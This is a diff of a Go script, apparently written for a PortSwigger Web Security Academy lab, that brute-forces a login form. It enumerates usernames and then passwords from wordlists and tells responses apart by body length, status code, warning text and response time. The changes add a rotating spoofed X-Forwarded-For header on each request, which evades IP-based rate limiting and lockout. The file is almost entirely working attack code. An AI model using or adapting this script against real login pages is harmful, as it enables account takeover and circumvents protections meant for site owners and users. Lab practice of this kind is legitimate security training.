@@ -15,7 +15,7 @@ import (
 	"time"
 )
 
-var url = "https://0ad7005204c418ac805699c6002b002d.web-security-academy.net/login"
+var url = "https://0a530096031a9ccc84aab5ea00b200ab.web-security-academy.net/login"
 
 func writeFields(writer *multipart.Writer, textFields map[string]string) {
 	for key, val := range textFields {
@@ -34,10 +34,10 @@ func createClient() *http.Client {
 		log.Fatalf("create cookie jar: %v", err)
 	}
 
-  client := &http.Client{
-    Timeout: 10 * time.Second,
-    Jar:     jar,
-  }
+	client := &http.Client{
+		Timeout: 10 * time.Second,
+		Jar:     jar,
+	}
 	return client
 }
 
@@ -51,13 +51,17 @@ func readLines(filePath string) []string {
 	return lines
 }
 
-func sendRequest(client *http.Client, url string, body *bytes.Buffer, contentType string) (*http.Response, []byte) {
+func sendRequest(client *http.Client, url string, body *bytes.Buffer, headers map[string]string) (*http.Response, []byte, time.Duration) {
 	req, err := http.NewRequest(http.MethodPost, url, body)
 	if err != nil {
 		log.Fatalf("create request: %v", err)
 	}
-	req.Header.Set("Content-Type", contentType)
 
+	for key, val := range headers {
+		req.Header.Set(key, val)
+	}
+
+	start := time.Now()
 	resp, err := client.Do(req)
 	if err != nil {
 		log.Fatalf("send request: %v", err)
@@ -69,7 +73,7 @@ func sendRequest(client *http.Client, url string, body *bytes.Buffer, contentTyp
 		log.Fatalf("read response body: %v", err)
 	}
 
-	return resp, content
+	return resp, content, time.Since(start)
 }
 
 // How Metric Scores
@@ -84,12 +88,12 @@ func sendRequest(client *http.Client, url string, body *bytes.Buffer, contentTyp
 //  - Optionally require a minimum score (e.g. > 1.0) so you don’t return a value if every metric has very large buckets.
 //  - Return *string plus the score/evidence if you want to print them.
 
-func inferCandidate(metrics []Metric) *string {
+func inferCandidate(metrics []*Metric) []string {
 	candidateScores := make(map[string]float64)
-  candidateEvidence := make(map[string][]string)
+	candidateEvidence := make(map[string][]string)
 
 	for i := range metrics {
-		metric := &metrics[i]
+		metric := metrics[i]
 		fmt.Printf("metric[%s] buckets:\n", metric.Name)
 
 		var minBucket []string
@@ -104,49 +108,81 @@ func inferCandidate(metrics []Metric) *string {
 		if minBucket == nil {
 			continue
 		}
-    score := 1.0 / float64(len(minBucket))
-    for _, entry := range minBucket {
-      candidateScores[entry] += score
-      candidateEvidence[entry] = append(candidateEvidence[entry], metric.Name)
-    }
+		score := 1.0 / float64(len(minBucket))
+		for _, entry := range minBucket {
+			candidateScores[entry] += score
+			candidateEvidence[entry] = append(candidateEvidence[entry], metric.Name)
+		}
 
 	}
 
 	var finalCandidates []string
-  var minimumRequiredScore float64 = 0.8
+	var minimumRequiredScore float64 = 0.5
 
 	for candidate, score := range candidateScores {
-    if score > minimumRequiredScore {
-     finalCandidates = append(finalCandidates, candidate) 
-    }
-	}
-
-	if len(finalCandidates) == 1 {
-		result := finalCandidates[0]
-		return &result
+		if score > minimumRequiredScore {
+			finalCandidates = append(finalCandidates, candidate)
+		}
 	}
 
 	if len(finalCandidates) > 1 {
-		log.Fatalf("ambiguous candidates found across metrics: %v", finalCandidates)
+		fmt.Printf("ambiguous candidates found across metrics: %v", finalCandidates)
 	}
 
+	return finalCandidates
+}
 
-	return nil
+type Observation struct {
+	Response *http.Response
+	Body     []byte
+	Latency  time.Duration
 }
 
 // Metric captures one dimension we can use to tell responses apart (body size, status code, etc.).
 type Metric struct {
 	Name     string
-	Evaluate func(*http.Response, []byte) string
+	Observe  func(line string, ob Observation) (string, bool)
+	Finalize func()
 	Groups   map[string][]string
 }
 
-func NewMetric(name string, evaluate func(*http.Response, []byte) string) Metric {
-	return Metric{
+func NewMetric(name string, observe func(line string, ob Observation) (string, bool)) *Metric {
+	return &Metric{
 		Name:     name,
-		Evaluate: evaluate,
+		Observe:  observe,
+		Finalize: nil,
 		Groups:   make(map[string][]string),
 	}
+}
+
+func NewLatencyMetric() *Metric {
+	type sample struct {
+		line    string
+		latency time.Duration
+	}
+	var samples []sample
+
+	metric := &Metric{
+		Name: "Latency",
+		Observe: func(line string, ob Observation) (string, bool) {
+			samples = append(samples, sample{line: line, latency: ob.Latency})
+			return "", false
+		},
+		Groups: make(map[string][]string),
+	}
+  metric.Finalize = func() {
+    if len(samples) == 0 {
+      return
+    }
+    slowest := samples[0]
+    for _, s := range samples[1:] {
+      if s.latency > slowest.latency {
+        slowest = s
+      }
+    }
+    metric.Groups["slowest"] = []string{slowest.line}
+  }
+	return metric
 }
 
 type EnumDefault struct {
@@ -154,7 +190,7 @@ type EnumDefault struct {
 	Password string
 }
 
-func enum(filePath string, enumDefault *EnumDefault, enumType string, metrics []Metric) *string {
+func enum(filePath string, enumDefault *EnumDefault, enumType string, metrics []*Metric) []string {
 	if len(metrics) == 0 {
 		log.Fatalf("no metrics provided for enum type %s", enumType)
 	}
@@ -192,7 +228,7 @@ func enum(filePath string, enumDefault *EnumDefault, enumType string, metrics []
 
 	lines := readLines(filePath)
 
-	for _, line := range lines {
+	for idx, line := range lines {
 		textFields[enumType] = line
 
 		body := &bytes.Buffer{}
@@ -200,13 +236,31 @@ func enum(filePath string, enumDefault *EnumDefault, enumType string, metrics []
 
 		writeFields(writer, textFields)
 
-		resp, content := sendRequest(client, url, body, writer.FormDataContentType())
+		//  203.0.113.0/24 is one of the RFC 5737 documentation ranges (192.0.2.0/24, 198.51.100.0/24, 203.0.113.0/24). They’re reserved for examples —no real hosts should use them
+		// spoofedIP := fmt.Sprintf("203.0.113.%d", (idx%254)+1)
+		spoofedIP := fmt.Sprintf("203.0.%d.%d", (idx/256)%256, (idx%254)+1)
+
+		headers := map[string]string{"X-Forwarded-For": spoofedIP, "Content-Type": writer.FormDataContentType()}
+
+		resp, content, latency := sendRequest(client, url, body, headers)
+
+		ob := Observation{Response: resp, Body: content, Latency: latency}
 
 		// fmt.Printf("[%d] %s -> %d\n", resp.StatusCode, line, len(content))
 
 		for i := range metrics {
-			key := metrics[i].Evaluate(resp, content)
-			metrics[i].Groups[key] = append(metrics[i].Groups[key], line)
+			if metrics[i].Observe == nil {
+				continue
+			}
+			if bucket, ok := metrics[i].Observe(line, ob); ok {
+				metrics[i].Groups[bucket] = append(metrics[i].Groups[bucket], line)
+			}
+		}
+	}
+
+	for i := range metrics {
+		if metrics[i].Finalize != nil {
+			metrics[i].Finalize()
 		}
 	}
 
@@ -214,40 +268,36 @@ func enum(filePath string, enumDefault *EnumDefault, enumType string, metrics []
 	return candidate
 }
 
-func defaultMetrics() []Metric {
+func defaultMetrics() []*Metric {
 	// Body length is still a useful baseline, but pairing it with the status code shows
 	// how multiple metrics can be combined without changing the enum logic.
-	return []Metric{
-		NewMetric("body-length", func(resp *http.Response, content []byte) string {
-			return strconv.Itoa(len(content))
+	return []*Metric{
+		NewMetric("body-length", func(_ string, ob Observation) (string, bool) {
+			return strconv.Itoa(len(ob.Body)), true
 		}),
-		NewMetric("status-code", func(resp *http.Response, content []byte) string {
-			return strconv.Itoa(resp.StatusCode)
+		NewMetric("status-code", func(_ string, ob Observation) (string, bool) {
+			return strconv.Itoa(ob.Response.StatusCode), true
 		}),
-		NewMetric("error-message", func(resp *http.Response, content []byte) string {
+		NewMetric("error-message", func(_ string, ob Observation) (string, bool) {
 			re := regexp.MustCompile(`<p class=is-warning[^>]*>(.*?)</p>`)
-			matches := re.FindSubmatch(content)
+			matches := re.FindSubmatch(ob.Body)
 			if len(matches) > 1 {
 				text := string(matches[1])
-				return text
+				return text, true
 			}
-			return ""
+			return "", false
 		}),
+		NewLatencyMetric(),
 	}
 }
 
 func main() {
-	username := enum("usernames.txt", &EnumDefault{Username: "user", Password: "pass"}, "username", defaultMetrics())
-	if username == nil {
-		log.Fatalf("username enumeration failed; no unique candidate found")
-	} else {
-    fmt.Printf("Found username: %s\n", *username)
-   }
+	fmt.Printf("Enumerating username...\n")
+	usernames := enum("usernames.txt", &EnumDefault{Username: "user", Password: "pass"}, "username", defaultMetrics())
+	fmt.Printf("\nFound username candidates: %s\n", usernames)
 
-	password := enum("passwords.txt", &EnumDefault{Username: *username, Password: "pass"}, "password", defaultMetrics())
-	if password == nil {
-		log.Fatalf("password enumeration failed; no unique candidate found")
-	} else {
-    fmt.Printf("Found pass: %s\n", password)
-  }
+	fmt.Printf("Enumerating password...\n")
+	for _, username := range usernames {
+		enum("passwords.txt", &EnumDefault{Username: username, Password: "pass"}, "password", defaultMetrics())
+	}
 }
